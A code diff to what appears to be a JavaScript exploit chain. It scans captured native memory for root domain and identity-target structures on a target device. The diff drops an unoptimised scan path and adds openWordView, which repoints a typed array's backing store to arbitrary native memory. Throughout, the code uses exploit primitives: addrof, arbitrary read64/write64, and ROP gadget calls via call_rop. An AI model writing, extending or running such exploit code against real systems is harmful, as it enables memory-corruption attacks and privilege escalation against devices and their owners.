@@ -31,8 +31,6 @@ const {
  */
 export async function inspectFspIdentityTargetsReadOnly(input) {
     const config = input.config;
-    const optimizeRootCandidateScan = input.optimizeRootCandidateScan === true;
-    const collectRootScanTiming = input.collectRootScanTiming === true;
     const addressPlan = input.addressPlan;
     const candidateHandle = input.candidateHandle;
     let domainSession = input.domainSession;
@@ -54,7 +52,7 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
     var retainedHeader1High = Number(retainedHeader1 >> 32n);
     var retainedStorageLow = Number(addressPlan.storageSize) >>> 0;
     var retainedStorageHigh = Math.floor(Number(addressPlan.storageSize) / 0x100000000);
-    var rootTiming = {startedAt: collectRootScanTiming ? Date.now() : 0,
+    var rootTiming = {startedAt: Date.now(),
         clearMs: 0, readMs: 0, tailMs: 0, viewMs: 0,
         scanMs: 0, chunksRead: 0, wordReads: 0,
         capturePath: "read64"};
@@ -157,14 +155,6 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
 
     function copyNativeBytes(pointer, length) {
         var bytes = new Array(length);
-
-        if (!optimizeRootCandidateScan) {
-            for (var i = 0; i < length; i++) {
-                bytes[i] = Number(read8(pointer + BigInt(i)));
-            }
-            return bytes;
-        }
-
         var wordEnd = length - length % 8;
         for (var wordOffset = 0; wordOffset < wordEnd; wordOffset += 8) {
             var word = read64(pointer + BigInt(wordOffset));
@@ -179,45 +169,6 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
         return bytes;
     }
 
-
-    function scanRetainedNativeChunk(buffer, chunkAddress, scanArrays) {
-        var chunkLength = config.ROOT_CAPTURE_CHUNK;
-
-        if (scanArrays) {
-            for (var offset = 0; offset + 0x5A0 <= chunkLength; offset += 8) {
-                if (hasInvalidNativeRetainedArrayHeader(buffer, offset)) {
-                    continue;
-                }
-
-                var tail = copyNativeBytes(buffer + BigInt(offset + 0x30), 0x570);
-                // Reuse the reference tail-shape guard exactly, on a compact local view.
-                var candidate = new Array(0x5A0);
-                for (var ti = 0; ti < tail.length; ti++) {
-                    candidate[0x30 + ti] = tail[ti];
-                }
-
-                if (!isSafeCacheTailOrCleanEntries(candidate, 0x30,
-                                                   Number(addressPlan.storageSize))) {
-                    continue;
-                }
-
-                rememberRetainedArray(chunkAddress + offset, [
-                    ...copyNativeBytes(buffer + BigInt(offset), 0x30), ...tail
-                ], 0);
-            }
-        }
-
-        for (var ownerOffset = 0; ownerOffset + 0x78 <= chunkLength;
-            ownerOffset += 8) {
-            if (hasInvalidNativeRetainedOwnerHeader(buffer, ownerOffset)) {
-                continue;
-            }
-
-            var ownerBytes = copyNativeBytes(buffer + BigInt(ownerOffset), 0x78);
-            rememberRetainedOwner(chunkAddress + ownerOffset,
-                                  ownerBytes, 0);
-        }
-    }
 
     function scanRetainedBoundary(previousTail, previousStart, headBytes) {
         if (!previousTail || previousTail.length !== 0x5A0 ||
@@ -241,7 +192,7 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
         domainSession: ok ? domainSession : null,
         rootCandidateRetryable, rootPidRead,
         verifiedIdentityTargets: ok ? verifiedIdentityTargets : null,
-        rootTiming: collectRootScanTiming ? {
+        rootTiming: {
             clearMs: rootTiming.clearMs,
             readMs: rootTiming.readMs,
             tailMs: rootTiming.tailMs,
@@ -252,7 +203,7 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
                 rootTiming.clearMs - rootTiming.readMs - rootTiming.scanMs),
             chunksRead: rootTiming.chunksRead,
             wordReads: rootTiming.wordReads
-        } : null});
+        }});
     rootCandidateRetryable = false;
     var opened = openDomainSession();
 
@@ -296,23 +247,20 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
          * capture. It is null whenever the core exposes no `addrof` or the self-test
          * refuses, and the scan then keeps the read64 path.
          */
-        chunkView = optimizeRootCandidateScan
-            ? openChunkView(captureBuf, config.ROOT_CAPTURE_CHUNK) : null;
+        chunkView = openChunkView(captureBuf, config.ROOT_CAPTURE_CHUNK);
 
-        if (collectRootScanTiming) {
-            /*
-             * "view+bytes" says the boundary pass could read its bytes through the view.
-             * A plain "view" means V8 kept a pointer per view, so only the word loop uses
-             * it and the tail keeps the read64 cost, which is worth knowing before
-             * blaming a missing gain on the wrong change.
-             */
-            if (!chunkView) {
-                rootTiming.capturePath = "read64";
-            } else if (chunkView.bytes) {
-                rootTiming.capturePath = "view+bytes";
-            } else {
-                rootTiming.capturePath = "view";
-            }
+        /*
+         * "view+bytes" says the boundary pass could read its bytes through the view.
+         * A plain "view" means V8 kept a pointer per view, so only the word loop uses
+         * it and the tail keeps the read64 cost, which is worth knowing before
+         * blaming a missing gain on the wrong change.
+         */
+        if (!chunkView) {
+            rootTiming.capturePath = "read64";
+        } else if (chunkView.bytes) {
+            rootTiming.capturePath = "view+bytes";
+        } else {
+            rootTiming.capturePath = "view";
         }
 
         var domainCandidates = [];
@@ -335,42 +283,34 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
                 return lookupResult(false);
             }
 
-            var clearStartedAt = collectRootScanTiming ? Date.now() : 0;
+            var clearStartedAt = Date.now();
             call_rop(GADGET_MEMSET, captureBuf, 0xA5n,
                      BigInt(config.ROOT_CAPTURE_CHUNK));
 
-            if (collectRootScanTiming) {
-                rootTiming.clearMs += Date.now() - clearStartedAt;
-            }
+            rootTiming.clearMs += Date.now() - clearStartedAt;
 
-            var readStartedAt = collectRootScanTiming ? Date.now() : 0;
+            var readStartedAt = Date.now();
             var captureReply = ipcStorageRead(candidateHandle, chunkOffset,
                                               config.ROOT_CAPTURE_CHUNK, captureBuf);
 
-            if (collectRootScanTiming) {
-                rootTiming.readMs += Date.now() - readStartedAt;
-            }
+            rootTiming.readMs += Date.now() - readStartedAt;
 
             if (captureReply.error !== 0) {
                 return lookupResult(false);
             }
 
-            if (collectRootScanTiming) {
-                rootTiming.chunksRead++;
-            }
+            rootTiming.chunksRead++;
 
-            var scanStartedAt = collectRootScanTiming ? Date.now() : 0;
+            var scanStartedAt = Date.now();
 
             if (!hasByteDifferentFast(captureBuf,
                                       config.ROOT_CAPTURE_CHUNK, 0xA5)) {
-                if (collectRootScanTiming) {
-                    rootTiming.scanMs += Date.now() - scanStartedAt;
-                }
+                rootTiming.scanMs += Date.now() - scanStartedAt;
 
                 return lookupResult(false);
             }
 
-            var tailStartedAt = collectRootScanTiming ? Date.now() : 0;
+            var tailStartedAt = Date.now();
             var boundaryHead;
 
             if (chunkView && chunkView.bytes) {
@@ -381,10 +321,6 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
 
             scanRetainedBoundary(retainedBoundaryTail,
                                  retainedBoundaryAddress, boundaryHead);
-
-            if (!optimizeRootCandidateScan) {
-                scanRetainedNativeChunk(captureBuf, chunkAddress, true);
-            }
 
             if (chunkView && chunkView.bytes) {
                 retainedBoundaryTail = toByteArray(chunkView.bytes,
@@ -397,48 +333,37 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
             retainedBoundaryAddress = chunkAddress +
                 config.ROOT_CAPTURE_CHUNK - 0x5A0;
 
-            if (collectRootScanTiming) {
-                rootTiming.tailMs += Date.now() - tailStartedAt;
-            }
+            rootTiming.tailMs += Date.now() - tailStartedAt;
 
             var scanInput = {buffer: captureBuf,
                 chunkAddress, carry, candidates: domainCandidates,
                 seen: domainCandidateSeen, config,
-                scanRetainedArrays: optimizeRootCandidateScan,
                 retainedOwnerSize: BigInt(addressPlan.storageSize),
                 retainedHeader0, retainedHeader1,
                 rememberRetainedArray, rememberRetainedOwner,
                 copyNativeBytes};
             var scannedChunk;
-            var viewStartedAt = collectRootScanTiming ? Date.now() : 0;
+            var viewStartedAt = Date.now();
 
-            if (!optimizeRootCandidateScan) {
-                scannedChunk = scanRootDomainChunk(scanInput);
-            } else if (chunkView) {
+            if (chunkView) {
                 scanInput.words = chunkView.words;
                 scannedChunk = scanRootDomainChunkFromView(scanInput);
             } else {
                 scannedChunk = scanRootDomainChunkPrefiltered(scanInput);
             }
 
-            if (collectRootScanTiming) {
-                rootTiming.viewMs += Date.now() - viewStartedAt;
-            }
+            rootTiming.viewMs += Date.now() - viewStartedAt;
 
             domainCandidates = scannedChunk.candidates;
             domainCandidateSeen = scannedChunk.seen;
 
-            if (collectRootScanTiming) {
-                rootTiming.wordReads += scannedChunk.reads || 0;
-            }
+            rootTiming.wordReads += scannedChunk.reads || 0;
 
             carry = captureDomainTail({buffer: captureBuf, chunkAddress,
                 config, copyNativeBytes});
             captureChunksDone++;
 
-            if (collectRootScanTiming) {
-                rootTiming.scanMs += Date.now() - scanStartedAt;
-            }
+            rootTiming.scanMs += Date.now() - scanStartedAt;
 
             var progressChunk = Math.ceil(config.ROOT_CAPTURE_CHUNKS / 2);
 
@@ -974,23 +899,6 @@ export async function inspectFspIdentityTargetsReadOnly(input) {
         return !isWordEqual(bytes, offset + 0x60, 14, 0);
     }
 
-    function hasInvalidNativeRetainedArrayHeader(buffer, offset) {
-        return read64(buffer + BigInt(offset)) !== retainedHeader0 ||
-            read64(buffer + BigInt(offset + 8)) !== retainedHeader1 ||
-            Number(read8(buffer + BigInt(offset + 0x10))) !== 0 ||
-            read64(buffer + BigInt(offset + 0x18)) !== 0n ||
-            read64(buffer + BigInt(offset + 0x20)) !== 0n ||
-            read64(buffer + BigInt(offset + 0x28)) !== 0n;
-    }
-
-    function hasInvalidNativeRetainedOwnerHeader(buffer, ownerOffset) {
-        return read64(buffer + BigInt(ownerOffset + 0x20)) !==
-                BigInt(addressPlan.storageSize) ||
-            read64(buffer + BigInt(ownerOffset + 0x28)) !== 0x4000n ||
-            read64(buffer + BigInt(ownerOffset + 0x50)) !== 0x5A0n ||
-            Number(read32(buffer + BigInt(ownerOffset + 0x58))) !== 10 ||
-            read64(buffer + BigInt(ownerOffset + 0x60)) !== 14n;
-    }
 }
 
 // ----- Heap-pointer link scanning -----
@@ -1046,68 +954,6 @@ export function scanNativeLinkBuffer(input) {
 }
 
 // ----- Root domain table scanning -----
-
-/** Scan one captured chunk for domain-wrapper candidates, eight bytes at a time. */
-export function scanRootDomainChunk(input) {
-    const config = input.config;
-    const buffer = input.buffer;
-    const chunkAddress = input.chunkAddress;
-    const carry = input.carry;
-    const candidates = input.candidates.slice();
-    const seen = {...input.seen};
-    for (var offset = 0; offset + 0x20 <= config.ROOT_CAPTURE_CHUNK;
-        offset += 8) {
-        var candidateAddress = chunkAddress + offset;
-        var candidateFirst = read64(buffer + BigInt(offset));
-        var candidateSecond = read64(buffer + BigInt(offset + 8));
-        var candidateManager = read64(buffer + BigInt(offset + 0x18));
-        var candidate = recordRootDomainCandidate(candidateAddress,
-                                                  candidateFirst, candidateSecond, candidateManager);
-
-        if (candidate) {
-            var key = candidate.address.toString(16) + ":" +
-                candidate.rootVptr.toString(16) + ":" +
-                candidate.manager.toString(16);
-
-            if (!seen[key]) {
-                seen[key] = true;
-                candidates.push(candidate);
-            }
-        }
-    }
-
-    if (carry && carry.bytes.length === 0x18) {
-        var boundary = carry.bytes.slice();
-        for (var byteIndex = 0; byteIndex < 0x18; byteIndex++) {
-            boundary.push(Number(read8(buffer + BigInt(byteIndex))));
-        }
-        for (var boundaryOffset = 0; boundaryOffset < 0x18;
-            boundaryOffset += 8) {
-            var boundaryAddress = carry.address + boundaryOffset;
-            var boundaryFirst = AnalysisBytes.readU64LE(boundary, boundaryOffset);
-            var boundarySecond = AnalysisBytes.readU64LE(boundary,
-                                                         boundaryOffset + 8);
-            var boundaryManager = AnalysisBytes.readU64LE(boundary,
-                                                          boundaryOffset + 0x18);
-            var boundaryCandidate = recordRootDomainCandidate(boundaryAddress,
-                                                              boundaryFirst, boundarySecond, boundaryManager);
-
-            if (boundaryCandidate) {
-                var boundaryKey = boundaryCandidate.address.toString(16) + ":" +
-                    boundaryCandidate.rootVptr.toString(16) + ":" +
-                    boundaryCandidate.manager.toString(16);
-
-                if (!seen[boundaryKey]) {
-                    seen[boundaryKey] = true;
-                    candidates.push(boundaryCandidate);
-                }
-            }
-        }
-    }
-
-    return {candidates, seen};
-}
-
 
 /**
  * The same pass, filtered. The retained owner layout folds into the wrapper scan
@@ -1173,7 +1019,7 @@ export function scanRootDomainChunkPrefiltered(input) {
          * fetched when that condition holds or when a cache-array header matches,
          * so both searches still run to completion.
          */
-        if (input.scanRetainedArrays && offset + 0x5A0 <=
+        if (offset + 0x5A0 <=
                 config.ROOT_CAPTURE_CHUNK &&
             candidateFirst === input.retainedHeader0) {
             candidateSecond = read64(candidatePointer + 8n);
@@ -1333,7 +1179,7 @@ export function scanRootDomainChunkFromView(input) {
         }
 
         var firstLow = words[wordIndex];
-        var headerMatch = input.scanRetainedArrays && offset + 0x5A0 <= chunkLength &&
+        var headerMatch = offset + 0x5A0 <= chunkLength &&
             firstLow === header0Low && firstHigh === header0High;
         /*
          * isCanonicalPointer, decided on 32 bits: 0x100000000 <= value < 0x8000000000
@@ -1594,6 +1440,75 @@ function closeChunkView(view) {
 
     writeViewPointer(view.wordsObject, view.savedWordsExternal, view.savedWordsBase);
     writeViewPointer(view.bytesObject, view.savedBytesExternal, view.savedBytesBase);
+}
+
+/**
+ * Point one Uint32Array view at a native buffer and prove it follows.
+ *
+ * Same repointing trick as `openChunkView`, without the byte view: the snapshot scan reads
+ * aligned qwords only. The marker self-test writes eight bytes and puts the original word
+ * back, because unlike a freshly-read capture chunk the snapshot's first bytes are read back
+ * (the prefix comparison) and must survive the probe. A view that kept its own buffer fails
+ * the test and is refused; the caller then stays on the read64 path.
+ *
+ * @param {bigint} address Native buffer address.
+ * @param {number} length Buffer length in bytes.
+ * @returns {object|null} A view handle for closeWordView, or null when addrof or the self-test refuses.
+ */
+export function openWordView(address, length) {
+    if (typeof addrof !== "function") {
+        return null;
+    }
+
+    const words = new Uint32Array(length >>> 2);
+    const addressBig = BigInt(address);
+    let object = 0n;
+    let savedExternal = 0n;
+    let savedBase = 0n;
+    let repointed = false;
+
+    try {
+        object = addrof(words);
+        savedExternal = read64(object + 0x28n);
+        savedBase = read64(object + 0x30n);
+        write64(object + 0x28n, addressBig);
+        write64(object + 0x30n, 0n);
+        repointed = true;
+
+        const savedWord = read64(addressBig);
+        let marked = false;
+
+        try {
+            write64(addressBig, CHUNK_VIEW_MARKER);
+            marked = words[0] === CHUNK_VIEW_MARKER_LOW &&
+                words[1] === CHUNK_VIEW_MARKER_HIGH;
+        } finally {
+            write64(addressBig, savedWord);
+        }
+
+        if (marked) {
+            return {words, object, savedExternal, savedBase};
+        }
+    } catch {
+        /* Fall through to the restore below. */
+    }
+
+    if (repointed) {
+        write64(object + 0x28n, savedExternal);
+        write64(object + 0x30n, savedBase);
+    }
+
+    return null;
+}
+
+/** Give a words view its own buffer back; callers run this on every exit of the sweep. */
+export function closeWordView(handle) {
+    if (!handle) {
+        return;
+    }
+
+    write64(handle.object + 0x28n, handle.savedExternal);
+    write64(handle.object + 0x30n, handle.savedBase);
 }
 
 /** Copy the last 0x18 bytes of a capture chunk, which carry the domain tail. */
